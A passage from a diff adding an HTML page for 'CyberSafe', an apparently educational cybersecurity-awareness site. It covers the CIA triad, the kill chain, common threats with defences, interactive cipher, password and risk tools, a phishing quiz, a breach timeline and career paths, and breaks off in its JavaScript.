+        <a href="#tool-library" class="btn btn-ghost">Browse Tool Library</a>
+      </div>
+      <div class="stats">
+        <div class="stat"><div class="stat-num">90%+</div><div class="stat-label">of successful breaches start with a human mistake — a click, a weak password, a fake login page.</div></div>
+        <div class="stat"><div class="stat-num">3.4B</div><div class="stat-label">phishing emails are estimated to be sent every single day worldwide.</div></div>
+        <div class="stat"><div class="stat-num">$4.9M</div><div class="stat-label">approximate average cost of a data breach for an organisation (global average).</div></div>
+      </div>
+      <p class="disclaimer">Note: these figures are widely cited industry approximations, included for illustration and scale — not precise measurements.</p>
+    </div>
+  </section>
+
+  <!-- CONCEPTS -->
+  <section class="section" id="concepts">
+    <div class="section-head">
+      <p class="section-tag">01 — Foundations</p>
+      <h2>The three pillars: the CIA Triad</h2>
+      <p>Almost everything in security is a trade-off between three goals. If you understand these, you understand why security decisions are made the way they are.</p>
+    </div>
+    <div class="grid grid-3">
+      <article class="card"><h3><span class="icon-badge">🔒</span> Confidentiality</h3><p>Only the right people can read the data. Achieved with encryption, access control, strong authentication and the principle of least privilege — nobody gets more access than their job requires.</p></article>
+      <article class="card"><h3><span class="icon-badge green">✅</span> Integrity</h3><p>Data hasn't been tampered with. Achieved with hashing, digital signatures, version control and audit logs. If an attacker changes a bank transfer amount, integrity is what catches it.</p></article>
+      <article class="card"><h3><span class="icon-badge purple">⚡</span> Availability</h3><p>Systems work when you need them. Achieved with backups, redundancy, rate limiting and DDoS protection. Ransomware attacks are mostly an attack on availability.</p></article>
+    </div>
+    <div class="section-head" style="margin-top:56px;"><h2 style="font-size:1.3rem;">Supporting ideas worth knowing</h2></div>
+    <div class="grid grid-3">
+      <article class="card"><h3><span class="icon-badge amber">🛡️</span> Defence in depth</h3><p>Never rely on one control. Layer them: firewall, patching, MFA, monitoring, backups, user training. When one layer fails, the next one still holds.</p></article>
+      <article class="card"><h3><span class="icon-badge red">🎯</span> Threat model thinking</h3><p>Ask three questions: What am I protecting? Who would want it? How would they get it? Security that ignores the actual attacker is just decoration.</p></article>
+      <article class="card"><h3><span class="icon-badge">🧩</span> Zero trust</h3><p>"Never trust, always verify." Being inside the network doesn't make a device or user trustworthy. Every request gets authenticated and authorised.</p></article>
+    </div>
+  </section>
+
+  <!-- KILL CHAIN -->
+  <section class="section" id="killchain">
+    <div class="section-head">
+      <p class="section-tag">02 — Attack Lifecycle</p>
+      <h2>The Cyber Kill Chain</h2>
+      <p>Every sophisticated attack follows a predictable sequence of stages. Defenders study this model so they can break the chain as early as possible — ideally at stage one, before anything is weaponised. Click a stage to see what happens and where to stop it.</p>
+    </div>
+    <div class="kc-steps" id="kcSteps">
+      <button class="kc-step active" data-step="0"><span class="kc-num">1</span><span class="kc-label">Reconnaissance</span></button>
+      <button class="kc-step" data-step="1"><span class="kc-num">2</span><span class="kc-label">Weaponisation</span></button>
+      <button class="kc-step" data-step="2"><span class="kc-num">3</span><span class="kc-label">Delivery</span></button>
+      <button class="kc-step" data-step="3"><span class="kc-num">4</span><span class="kc-label">Exploitation</span></button>
+      <button class="kc-step" data-step="4"><span class="kc-num">5</span><span class="kc-label">Installation</span></button>
+      <button class="kc-step" data-step="5"><span class="kc-num">6</span><span class="kc-label">Command &amp; Control</span></button>
+      <button class="kc-step" data-step="6"><span class="kc-num">7</span><span class="kc-label">Actions</span></button>
+    </div>
+    <div class="kc-detail" id="kcDetail"></div>
+  </section>
+
+  <!-- THREATS -->
+  <section class="section" id="threats">
+    <div class="section-head">
+      <p class="section-tag">03 — Threat Library</p>
+      <h2>The attacks you'll actually meet</h2>
+      <p>You don't need to memorise these. You need to recognise the patterns — because attackers reuse the same handful of tricks again and again.</p>
+    </div>
+    <div class="grid grid-2">
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge amber">🎣</span><div><div class="threat-name">Phishing</div><div class="threat-type">Social engineering</div></div></div>
+        <p>Fake emails, texts or messages that impersonate someone you trust — your bank, your boss, a delivery company. The goal is to make you click a link, open an attachment, or hand over credentials on a convincing fake login page.</p>
+        <div class="defend"><strong>Defend:</strong> Hover to check the real link before clicking. Never enter credentials from a link in an email — go to the site directly. Verify unusual requests through a second channel.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge red">🦠</span><div><div class="threat-name">Malware</div><div class="threat-type">Malicious software</div></div></div>
+        <p>An umbrella term for viruses, trojans, spyware, keyloggers and worms. Usually arrives via a downloaded file, a cracked piece of software, a malicious browser extension, or an infected USB drive.</p>
+        <div class="defend"><strong>Defend:</strong> Download only from official sources. Keep your OS and browser updated. Avoid "free" versions of paid software — the price is your data.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge red">💰</span><div><div class="threat-name">Ransomware</div><div class="threat-type">Extortion</div></div></div>
+        <p>Malware that encrypts your files and demands payment for the decryption key. Modern variants also steal your data first and threaten to publish it — so paying doesn't guarantee anything.</p>
+        <div class="defend"><strong>Defend:</strong> Follow the 3-2-1 backup rule: 3 copies, 2 different media, 1 off-site. Test your restores. A backup you've never restored is a hope, not a plan.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge purple">🎭</span><div><div class="threat-name">Social engineering</div><div class="threat-type">Human exploitation</div></div></div>
+        <p>Hacking the person instead of the machine. Pretexting, impersonating IT support, urgency pressure, authority bias, tailgating into a building. It works because trust and helpfulness are normal human traits.</p>
+        <div class="defend"><strong>Defend:</strong> Urgency is a red flag. Legitimate organisations never demand instant action or payment in gift cards. Slow down, verify, and it's fine to say no.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge">🔑</span><div><div class="threat-name">Credential stuffing</div><div class="threat-type">Automated attack</div></div></div>
+        <p>Attackers take username/password pairs leaked from one breached site and replay them across hundreds of other sites. It works because people reuse passwords — a breach at a recipe site can become a breach of your email.</p>
+        <div class="defend"><strong>Defend:</strong> Unique password for every account, stored in a password manager. Enable MFA everywhere it's offered — it breaks the attack completely.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge amber">📡</span><div><div class="threat-name">Man-in-the-middle</div><div class="threat-type">Network interception</div></div></div>
+        <p>Someone sits between you and the service you're using, reading or altering traffic. Classic on open public Wi-Fi, or via a rogue hotspot named "Free_Airport_WiFi".</p>
+        <div class="defend"><strong>Defend:</strong> Avoid sensitive logins on public Wi-Fi. Use HTTPS everywhere. A reputable VPN encrypts the whole connection on untrusted networks.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge purple">💉</span><div><div class="threat-name">Injection attacks</div><div class="threat-type">Application flaw</div></div></div>
+        <p>When an application passes untrusted input to an interpreter — SQL, a shell, a template — and the input is executed as code. Still one of the most common web vulnerabilities, decades after it was first described.</p>
+        <div class="defend"><strong>Defend:</strong> For developers: parameterised queries, input validation, output encoding, least-privilege database accounts. Never build queries by string concatenation.</div>
+      </article>
+      <article class="card threat">
+        <div class="threat-meta"><span class="icon-badge red">🌊</span><div><div class="threat-name">DDoS</div><div class="threat-type">Denial of service</div></div></div>
+        <p>Flooding a service with traffic from thousands of compromised devices until it collapses. Often used as a distraction while another attack is carried out, or as revenge or extortion.</p>
+        <div class="defend"><strong>Defend:</strong> Mostly an infrastructure concern — rate limiting, CDNs and DDoS mitigation services. For individuals, the risk is mainly "the site is down".</div>
+      </article>
+    </div>
+    <div class="section-head" style="margin-top:56px;"><h2 style="font-size:1.3rem;">Who's behind the attacks?</h2></div>
+    <div class="actors">
+      <div class="actor"><div class="actor-icon">🧒</div><div class="actor-name">Script kiddies</div><p>Low-skill attackers using ready-made tools. Often opportunistic, sometimes just curious. Still dangerous because the tools are effective.</p></div>
+      <div class="actor"><div class="actor-icon">💼</div><div class="actor-name">Cybercriminals</div><p>Financially motivated. Run ransomware, phishing and fraud as a business. The most common threat to individuals.</p></div>
+      <div class="actor"><div class="actor-icon">🏴</div><div class="actor-name">Hacktivists</div><p>Politically or socially motivated. Defacement, leaks, DDoS. Target organisations they disagree with.</p></div>
+      <div class="actor"><div class="actor-icon">🕵️</div><div class="actor-name">Nation-states</div><p>Well-funded, patient, sophisticated. Target governments, critical infrastructure, and supply chains. Often espionage-focused.</p></div>
+      <div class="actor"><div class="actor-icon">🏢</div><div class="actor-name">Insiders</div><p>Employees or contractors who misuse legitimate access. Accidental or malicious. Often the hardest to detect.</p></div>
+    </div>
+  </section>
+
+  <!-- CRYPTO LAB -->
+  <section class="section" id="crypto">
+    <div class="section-head">
+      <p class="section-tag">04 — Cryptography Lab</p>
+      <h2>See how encryption actually works</h2>
+      <p>Cryptography is the mathematical backbone of confidentiality. This lab uses the classic Caesar cipher — one of the oldest ciphers in history — so you can see the core idea in action: transform readable text into unreadable text using a secret key.</p>
+    </div>
+    <div class="crypto">
+      <div class="crypto-row">
+        <div class="crypto-field">
+          <label for="plainText">Plaintext (what you want to protect)</label>
+          <textarea id="plainText" spellcheck="false">Meet me at the old library at noon</textarea>
+        </div>
+        <div class="crypto-field">
+          <label for="cipherText">Ciphertext (the encrypted output)</label>
+          <textarea id="cipherText" spellcheck="false" readonly></textarea>
+        </div>
+      </div>
+      <div class="shift-row">
+        <label for="shiftSlider">Shift (key)</label>
+        <input type="range" id="shiftSlider" min="1" max="25" value="3" />
+        <span class="shift-val" id="shiftVal">3</span>
+      </div>
+      <div class="alphabet-map">
+        <div class="row"><span class="lbl">Plain</span>ABCDEFGHIJKLMNOPQRSTUVWXYZ</div>
+        <div class="row"><span class="lbl">Cipher</span><span id="cipherAlphabet">DEFGHIJKLMNOPQRSTUVWXYZABC</span></div>
+      </div>
+      <p class="crypto-note">
+        <strong>Why this matters:</strong> the Caesar cipher is trivially broken — there are
+        only 25 possible keys, and frequency analysis cracks it in seconds. Modern
+        encryption (AES, RSA, TLS) uses keys that are astronomically large and
+        mathematically sophisticated. But the <em>concept</em> is identical: a small
+        amount of secret information (the key) transforms your data in a way that
+        only someone with the key can reverse. Keep the key safe, and the data stays safe.
+      </p>
+    </div>
+  </section>
+
+  <!-- PASSWORD LAB -->
+  <section class="section" id="tools">
+    <div class="section-head">
+      <p class="section-tag">05 — Password Lab</p>
+      <h2>How strong is your password?</h2>
+      <p>Type a password below to see how it would fare against an offline brute-force attack. Everything happens in your browser — nothing is sent anywhere, and nothing is stored. Still, please don't type your real password into a random website. Ever.</p>
+    </div>
+    <div class="tool">
+      <label for="pwInput">Test password</label>
+      <div class="pw-input-wrap">
+        <input type="password" id="pwInput" class="pw-input" placeholder="Try: Tr0ub4dor&amp;3 … or something better" autocomplete="off" spellcheck="false" />
+        <button class="pw-toggle" id="pwToggle" aria-label="Show or hide password">👁</button>
+      </div>
+      <div class="meter" id="pwMeter" aria-hidden="true"><span></span><span></span><span></span><span></span><span></span></div>
+      <div class="pw-verdict">
+        <div class="pw-strength" id="pwStrength">—</div>
+        <div class="pw-time" id="pwTime"></div>
+      </div>
+      <ul class="pw-tips" id="pwTips"></ul>
+    </div>
+  </section>
+
+  <!-- RISK MATRIX -->
+  <section class="section" id="risk">
+    <div class="section-head">
+      <p class="section-tag">06 — Risk Assessment</p>
+      <h2>Prioritise with a risk matrix</h2>
+      <p>Security is about allocating limited resources. The risk matrix is the standard tool for deciding what to fix first. Risk is the product of <strong>likelihood</strong> (how likely is this to happen?) and <strong>impact</strong> (how bad would it be?). Move the sliders to explore how the score changes.</p>
+    </div>
+    <div class="risk-tool">
+      <div class="risk-controls">
+        <div>
+          <label for="likSlider">Likelihood: <span class="val" id="likVal">3</span> / 5</label>
+          <input type="range" id="likSlider" min="1" max="5" value="3" />
+        </div>
+        <div>
+          <label for="impSlider">Impact: <span class="val" id="impVal">3</span> / 5</label>
+          <input type="range" id="impSlider" min="1" max="5" value="3" />
+        </div>
+      </div>
+      <div class="risk-result">
+        <div class="risk-score" id="riskScore">9</div>
+        <div class="risk-label" id="riskLabel">Medium risk</div>
+      </div>
+      <div class="risk-grid" id="riskGrid"></div>
+      <div class="risk-axis">Likelihood ↑ · Impact →</div>
+    </div>
+  </section>
+
+  <!-- QUIZ -->
+  <section class="section" id="quiz">
+    <div class="section-head">
+      <p class="section-tag">07 — Phishing Quiz</p>
+      <h2>Spot the phish</h2>
+      <p>Read each message and decide whether it's legitimate or a phishing attempt. There are six examples. Look closely at the sender address and the wording — that's usually where the lie is hiding.</p>
+    </div>
+    <div class="quiz-box" id="quizBox">
+      <div class="quiz-progress" id="quizProgress">Question 1 of 6</div>
+      <div class="email-mock" id="emailMock"></div>
+      <div class="quiz-actions">
+        <button class="btn btn-ghost" id="btnPhish">🚨 This is phishing</button>
+        <button class="btn btn-ghost" id="btnLegit">✅ This looks legitimate</button>
+      </div>
+      <div class="quiz-feedback" id="quizFeedback"></div>
+    </div>
+  </section>
+
+  <!-- CHECKLIST -->
+  <section class="section" id="checklist">
+    <div class="section-head">
+      <p class="section-tag">08 — Action Plan</p>
+      <h2>Your personal security checklist</h2>
+      <p>Tick off what you've already done. Your progress is saved in this browser only. Aim for the whole list — it takes an afternoon and dramatically reduces your risk.</p>
+    </div>
+    <div class="progress-wrap">
+      <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+      <div class="progress-label" id="progressLabel">0 of 10 complete</div>
+    </div>
+    <ul class="checklist" id="checklist">
+      <li><input type="checkbox" data-id="c1"><div class="cl-text">Use a password manager<span>Generate and store unique, long passwords for every account.</span></div></li>
+      <li><input type="checkbox" data-id="c2"><div class="cl-text">Enable two-factor authentication<span>Prioritise email, banking, and social accounts. Use an authenticator app over SMS where possible.</span></div></li>
+      <li><input type="checkbox" data-id="c3"><div class="cl-text">Turn on automatic updates<span>Operating system, browser, and apps. Most breaches exploit known bugs that were already patched.</span></div></li>
+      <li><input type="checkbox" data-id="c4"><div class="cl-text">Back up important data<span>3 copies, 2 media types, 1 off-site. Test a restore before you need it.</span></div></li>
+      <li><input type="checkbox" data-id="c5"><div class="cl-text">Check your accounts on haveibeenpwned.com<span>See which of your emails appear in known breaches, then change those passwords.</span></div></li>
+      <li><input type="checkbox" data-id="c6"><div class="cl-text">Lock your phone and laptop<span>PIN, password, or biometric on every device. Enable remote wipe if available.</span></div></li>
+      <li><input type="checkbox" data-id="c7"><div class="cl-text">Review app permissions<span>Revoke location, microphone, camera and contacts access from apps that don't need them.</span></div></li>
+      <li><input type="checkbox" data-id="c8"><div class="cl-text">Use HTTPS and verify before logging in<span>Never ignore a browser certificate warning. Check the domain name carefully.</span></div></li>
+      <li><input type="checkbox" data-id="c9"><div class="cl-text">Be careful on public Wi-Fi<span>Avoid banking and logins on open networks, or use a trusted VPN.</span></div></li>
+      <li><input type="checkbox" data-id="c10"><div class="cl-text">Know how to report an incident<span>If you suspect a compromise, disconnect, change passwords from a clean device, and tell your IT team or bank immediately.</span></div></li>
+    </ul>
+  </section>
+
+  <!-- CERTIFICATE -->
+  <section class="section" id="certificate">
+    <div class="section-head">
+      <p class="section-tag">09 — Recognition</p>
+      <h2>Certificate of completion</h2>
+      <p>Once you've worked through the module and the checklist, generate a certificate. Enter your name below, then print or save it as a PDF — it's a nice way to mark the learning.</p>
+    </div>
+    <div class="cert-holder">
+      <div class="cert-btns">
+        <input type="text" id="certNameInput" placeholder="Enter your name…" style="flex:1;min-width:220px;padding:13px 16px;font-size:.95rem;color:var(--text);background:#060a13;border:1px solid var(--border);border-radius:10px;outline:none;font-family:inherit;" />
+        <button class="btn btn-primary" id="certGenBtn">Generate certificate</button>
+        <button class="btn btn-ghost" id="certPrintBtn">🖨 Print / Save PDF</button>
+      </div>
+      <div class="cert" id="cert">
+        <div class="cert-seal">◈</div>
+        <div class="cert-heading">Certificate of Completion</div>
+        <div class="cert-sub">CyberSafe · Cybersecurity Fundamentals</div>
+        <p class="cert-text">This certifies that</p>
+        <div class="cert-name-out" id="certNameOut">Your Name Here</div>
+        <p class="cert-body">
+          has successfully completed the CyberSafe educational module on cybersecurity
+          fundamentals, demonstrating understanding of the CIA triad, the cyber kill chain,
+          common threat types, cryptography basics, password hygiene, risk assessment,
+          phishing awareness, open-source learning resources, the Kali Linux platform,
+          and a comprehensive command library of 60+ security tools.
+        </p>
+        <div class="cert-footer">
+          <div class="cert-sig"><div class="cert-line"></div><div class="cert-sig-label">Date</div></div>
+          <div class="cert-seal" style="margin:0;">◈</div>
+          <div class="cert-sig"><div class="cert-line"></div><div class="cert-sig-label">CyberSafe</div></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- REFERENCE HUB -->
+  <section class="section" id="reference">
+    <div class="section-head">
+      <p class="section-tag">10 — Reference Hub</p>
+      <h2>Glossary, breaches &amp; careers</h2>
+      <p>Three quick-reference resources: a searchable glossary of terms, a timeline of famous breaches, and a map of careers in the field.</p>
+    </div>
+    <div class="tabs">
+      <button class="tab-btn active" data-tab="glossary">📖 Glossary</button>
+      <button class="tab-btn" data-tab="breaches">🕰️ Breach Timeline</button>
+      <button class="tab-btn" data-tab="careers">🚀 Career Paths</button>
+    </div>
+
+    <div class="tab-panel active" id="tab-glossary">
+      <div class="glossary-search"><input type="search" id="glossarySearch" placeholder="Search terms (e.g. 'phishing', 'TLS', 'zero-day')…" /></div>
+      <div class="glossary-list" id="glossaryList"></div>
+    </div>
+
+    <div class="tab-panel" id="tab-breaches">
+      <div class="timeline">
+        <div class="timeline-item">
+          <div class="timeline-year">2013</div>
+          <div class="timeline-title">Yahoo — 3 billion accounts</div>
+          <div class="timeline-body">The largest known data breach in history. Attackers compromised email addresses, hashed passwords, security questions and dates of birth. Yahoo didn't fully disclose the scope until 2017.</div>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-year">2013</div>
+          <div class="timeline-title">Target — 40 million payment cards</div>
+          <div class="timeline-body">Attackers entered through an HVAC contractor's stolen credentials — a classic supply-chain compromise. Card data was captured from point-of-sale systems before the breach was detected.</div>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-year">2017</div>
+          <div class="timeline-title">Equifax — 147 million people</div>
+          <div class="timeline-body">An unpatched Apache Struts vulnerability — the patch had been available for months. Sensitive personal data including Social Security numbers was exposed. One of the costliest breaches in history.</div>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-year">2017</div>
+          <div class="timeline-title">WannaCry ransomware — 200,000+ computers</div>
+          <div class="timeline-body">Global ransomware outbreak that hit hospitals, telecoms and governments in 150 countries. It exploited an unpatched Windows vulnerability (EternalBlue) leaked from the NSA. A kill switch was eventually discovered — but the damage was done.</div>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-year">2020</div>
+          <div class="timeline-title">SolarWinds — 18,000+ customers</div>
+          <div class="timeline-body">A supply-chain attack: attackers compromised the SolarWinds Orion software update pipeline, distributing a backdoor to thousands of organisations including US government agencies. A watershed moment for supply-chain security.</div>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-year">2021</div>
+          <div class="timeline-title">Colonial Pipeline — 5,500 miles of fuel</div>
+          <div class="timeline-body">A single compromised password gave attackers access to a major US fuel pipeline. The pipeline was shut down, panic buying caused fuel shortages, and a $4.4M ransom was paid. A vivid reminder that IT and OT are now one security problem.</div>
+        </div>
+      </div>
+    </div>
+
+    <div class="tab-panel" id="tab-careers">
+      <div class="career-grid">
+        <div class="career-card">
+          <h3>🔍 SOC Analyst</h3>
+          <div class="career-salary">$55k – $95k · entry level</div>
+          <p>Monitors alerts, triages incidents, and is the first line of defence in a security operations centre. The classic entry point into the field.</p>
+          <div class="career-skills"><span class="career-skill">SIEM</span><span class="career-skill">Incident response</span><span class="career-skill">Networking</span></div>
+        </div>
+        <div class="career-card">
+          <h3>🧪 Penetration Tester</h3>
+          <div class="career-salary">$90k – $150k</div>
+          <p>Hired to break into systems — with permission — to find weaknesses before attackers do. Requires reporting and communication skills, not just technical chops.</p>
+          <div class="career-skills"><span class="career-skill">Web security</span><span class="career-skill">Linux</span><span class="career-skill">Scripting</span></div>
+        </div>
+        <div class="career-card">
+          <h3>⚙️ Security Engineer</h3>
+          <div class="career-salary">$110k – $170k</div>
+          <p>Builds and operates the controls that protect systems — identity, logging, encryption, network segmentation. Closer to software engineering than to ops.</p>
+          <div class="career-skills"><span class="career-skill">Cloud</span><span class="career-skill">IAM</span><span class="career-skill">Automation</span></div>
+        </div>
+        <div class="career-card">
+          <h3>🚨 Incident Responder</h3>
+          <div class="career-salary">$90k – $160k</div>
+          <p>Leads the response when an organisation has been breached. Forensic investigation, containment, recovery, and post-incident learning.</p>
+          <div class="career-skills"><span class="career-skill">DFIR</span><span class="career-skill">Malware analysis</span><span class="career-skill">Playbooks</span></div>
+        </div>
+        <div class="career-card">
+          <h3>📋 GRC Analyst</h3>
+          <div class="career-salary">$75k – $130k</div>
+          <p>Governance, risk and compliance. Maps controls to frameworks like ISO 27001 and NIST, and runs risk assessments. Less technical, very much in demand.</p>
+          <div class="career-skills"><span class="career-skill">ISO 27001</span><span class="career-skill">NIST CSF</span><span class="career-skill">Risk</span></div>
+        </div>
+        <div class="career-card">
+          <h3>🏛️ Security Architect</h3>
+          <div class="career-salary">$130k – $200k</div>
+          <p>Designs the overall security posture of an organisation. Typically a senior role after years of hands-on experience across multiple domains.</p>
+          <div class="career-skills"><span class="career-skill">Design</span><span class="career-skill">Threat modelling</span><span class="career-skill">Strategy</span></div>
+        </div>
+        <div class="career-card">
+          <h3>👔 CISO</h3>
+          <div class="career-salary">$180k – $350k+</div>
+          <p>Chief Information Security Officer. Owns the security programme, reports to the board, and translates risk into business language. A leadership role, not a technical one.</p>
+          <div class="career-skills"><span class="career-skill">Leadership</span><span class="career-skill">Budgeting</span><span class="career-skill">Compliance</span></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- GITHUB LEARNING HUB -->
+  <section class="section" id="github-hub">
+    <div class="section-head">
+      <p class="section-tag">11 — Open-Source Learning</p>
+      <h2>GitHub Learning Hub</h2>
+      <p>Some of the best cybersecurity education in the world is free, community-maintained, and hosted on GitHub. These repositories are actively used by learners and professionals alike. Star counts are a rough indicator of community trust — not a guarantee of quality.</p>
+    </div>
+    <div class="featured-repo" id="featuredRepo"></div>
+    <div class="hub-filters" id="hubFilters">
+      <button class="hub-filter active" data-cat="all">All</button>
+      <button class="hub-filter" data-cat="curated">📚 Curated Lists</button>
+      <button class="hub-filter" data-cat="labs">🧪 Hands-On Labs</button>
+      <button class="hub-filter" data-cat="roadmap">🗺️ Roadmaps</button>
+      <button class="hub-filter" data-cat="interactive">🖥️ Interactive</button>
+      <button class="hub-filter" data-cat="tools">🔧 Tools</button>
+    </div>
+    <div class="hub-grid" id="hubGrid"></div>
+    <div class="hub-note">
+      <strong>⚠️ A note on ethical use:</strong> Many of these repositories contain
+      offensive security tools and techniques. Use them only on systems you own or have
+      explicit written permission to test. The cybersecurity community takes ethics
+      seriously — so should you.
+    </div>
+  </section>
+
+  <!-- KALI LINUX HUB -->
+  <section class="section" id="kali-hub">
+    <div class="section-head">
+      <p class="section-tag">12 — Kali Linux</p>
+      <h2>Kali Linux: the OS for security learning</h2>
+      <p>Kali Linux is a Debian-based distribution built specifically for penetration testing, security auditing, and digital forensics. It ships with hundreds of pre-installed tools — and it's completely free. This section covers where to get it and how to run it safely. For a full list of commands, see the Tool Library section below.</p>
+    </div>
+    <h3 class="sub-head">📥 Download &amp; Installation Options</h3>
+    <div class="kali-grid" id="kaliDownloads"></div>
+    <div class="kali-cta">
+      <a href="https://www.kali.org/get-kali/" target="_blank" rel="noopener noreferrer" class="btn btn-primary">Official Kali Download Page →</a>
+      <span class="kali-cta-note">Always verify the SHA256 checksum after downloading.</span>
+    </div>
+  </section>
+
+  <!-- HACKING TOOLS COMMAND LIBRARY -->
+  <section class="section" id="tool-library">
+    <div class="section-head">
+      <p class="section-tag">13 — Command Library</p>
+      <h2>Security tools &amp; their commands</h2>
+      <p>
+        A categorized reference of 60+ widely used security tools, with real
+        command examples and a plain-English explanation of what each one does.
+        Every command is drawn from official documentation and established
+        community resources — and every one is for
+        <strong>authorized testing and learning only</strong>.
+      </p>
+    </div>
+    <div class="ht-filters" id="htFilters">
+      <button class="ht-filter active" data-cat="all">All Tools</button>
+      <button class="ht-filter" data-cat="recon">🔍 Recon</button>
+      <button class="ht-filter" data-cat="scan">📡 Scanning</button>
+      <button class="ht-filter" data-cat="exploit">⚔️ Exploitation</button>
+      <button class="ht-filter" data-cat="password">🔑 Password</button>
+      <button class="ht-filter" data-cat="web">🌐 Web App</button>
+      <button class="ht-filter" data-cat="wireless">📶 Wireless</button>
+      <button class="ht-filter" data-cat="sniff">👃 Sniffing</button>
+      <button class="ht-filter" data-cat="forensics">🔬 Forensics</button>
+      <button class="ht-filter" data-cat="social">🎭 Social Eng.</button>
+      <button class="ht-filter" data-cat="ad">🖥️ Active Directory</button>
+      <button class="ht-filter" data-cat="cloud">☁️ Cloud</button>
+      <button class="ht-filter" data-cat="re">🔬 Reverse Eng.</button>
+      <button class="ht-filter" data-cat="ids">🛡️ IDS / Audit</button>
+    </div>
+    <div class="ht-grid" id="htGrid"></div>
+    <div class="ht-ethics">
+      <strong>⚠️ Legal and ethical notice:</strong> Every command in this library is
+      for <em>educational purposes and authorized testing only</em>. Running these
+      against systems you do not own or lack written permission to test is illegal
+      in most jurisdictions. Practise in a lab: virtual machines, isolated networks,
+      or platforms like TryHackMe and HackTheBox. The cybersecurity community takes
+      ethics seriously — so should you.
+    </div>
+  </section>
+
+  <!-- RESOURCES -->
+  <section class="section" id="resources">
+    <div class="section-head">
+      <p class="section-tag">14 — Keep Learning</p>
+      <h2>Where to go next</h2>
+      <p>This page is a starting point. These free, reputable resources go much deeper — and none of them require a background in IT.</p>
+    </div>
+    <div class="grid grid-2">
+      <article class="card resource"><span class="icon-badge">📚</span><div><h3>Have I Been Pwned</h3><p>Check whether your email or phone number appears in a known data breach.</p><a href="https://haveibeenpwned.com" target="_blank" rel="noopener noreferrer">haveibeenpwned.com →</a></div></article>
+      <article class="card resource"><span class="icon-badge green">🎓</span><div><h3>TryHackMe</h3><p>Gamified, beginner-friendly labs that teach security hands-on, from the very basics upward.</p><a href="https://tryhackme.com" target="_blank" rel="noopener noreferrer">tryhackme.com →</a></div></article>
+      <article class="card resource"><span class="icon-badge purple">🕸️</span><div><h3>OWASP Top 10</h3><p>The industry-standard list of the ten most critical web application security risks.</p><a href="https://owasp.org/www-project-top-ten/" target="_blank" rel="noopener noreferrer">owasp.org →</a></div></article>
+      <article class="card resource"><span class="icon-badge amber">🚨</span><div><h3>CISA Resources</h3><p>Free guidance, alerts and toolkits from the US Cybersecurity &amp; Infrastructure Security Agency.</p><a href="https://www.cisa.gov/topics/cybersecurity-best-practices" target="_blank" rel="noopener noreferrer">cisa.gov →</a></div></article>
+      <article class="card resource"><span class="icon-badge red">🔍</span><div><h3>PhishTank &amp; APWG</h3><p>Report suspicious emails and browse live databases of confirmed phishing sites.</p><a href="https://phishtank.org" target="_blank" rel="noopener noreferrer">phishtank.org →</a></div></article>
+      <article class="card resource"><span class="icon-badge">🧪</span><div><h3>PortSwigger Web Security Academy</h3><p>Free, high-quality labs on injection, authentication flaws, XSS and much more.</p><a href="https://portswigger.net/web-security" target="_blank" rel="noopener noreferrer">portswigger.net →</a></div></article>
+    </div>
+  </section>
+
+</main>
+
+<footer>
+  <div class="foot-inner">
+    <p><strong>CyberSafe</strong> — an educational resource.</p>
+    <p>This site is for learning purposes only. It is not professional security advice. If you believe you've been compromised, contact a qualified professional and your bank.</p>
+  </div>
+</footer>
+
+<button id="toTop" aria-label="Back to top">↑</button>
+
+<script>
+/* =========================================================
+   1. Mobile nav
+   ========================================================= */
+const menuBtn  = document.getElementById('menuBtn');
+const navLinks = document.getElementById('navLinks');
+menuBtn.addEventListener('click', () => {
+  const open = navLinks.classList.toggle('open');
+  menuBtn.setAttribute('aria-expanded', String(open));
+});
+navLinks.querySelectorAll('a').forEach(link => {
+  link.addEventListener('click', () => {
+    navLinks.classList.remove('open');
+    menuBtn.setAttribute('aria-expanded', 'false');
+  });
+});
+
+const toTop = document.getElementById('toTop');
+window.addEventListener('scroll', () => {
+  toTop.classList.toggle('show', window.scrollY > 620);
+}, { passive: true });
+toTop.addEventListener('click', () => window.scrollTo({ top: 0, behavior: 'smooth' }));
+
+/* =========================================================
+   2. Cyber Kill Chain
+   ========================================================= */
+const KC = [
+  { title: 'Reconnaissance',
+    body: 'The attacker gathers information about the target: employees, technologies, exposed services, social media, leaked credentials. This is passive research — the victim usually has no idea it is happening.',
+    defend: 'Limit what you expose publicly. Keep an inventory of internet-facing assets. Monitor breach databases for your domain. A smaller attack surface is a smaller target.' },
+  { title: 'Weaponisation',
+    body: 'The attacker builds the actual exploit: a malicious document, a phishing email, a modified binary, or a ready-made exploit for a known vulnerability. Often combined with legitimate-looking documents or software.',
+    defend: 'You can\'t see this stage directly — but you can make it harder by keeping systems patched, using application allow-listing, and training users to distrust unexpected files.' },
+  { title: 'Delivery',
+    body: 'The weaponised payload is transmitted to the victim — by email attachment, a link to a malicious site, a poisoned USB drive, a compromised supply chain, or a network-facing exploit.',
+    defend: 'Email filtering, web filtering, attachment sandboxing, USB controls, and — most of all — user awareness. Almost every delivery relies on a human action.' },
+  { title: 'Exploitation',
+    body: 'The payload triggers the vulnerability it was designed for: an unpatched software bug, a macro that runs, a misconfigured service, or a user who was tricked into opening a file.',
+    defend: 'Patch management, exploit mitigation, endpoint protection, and disabling unnecessary features (macros, scripts, browser extensions).' },
+  { title: 'Installation',
+    body: 'The attacker establishes persistence on the compromised system — a backdoor, a scheduled task, a registry key, a malicious service. This lets them survive reboots and re-logins.',
+    defend: 'Endpoint detection and response (EDR), application whitelisting, monitoring of autorun locations, and periodic re-imaging of sensitive systems.' },
+  { title: 'Command & Control',
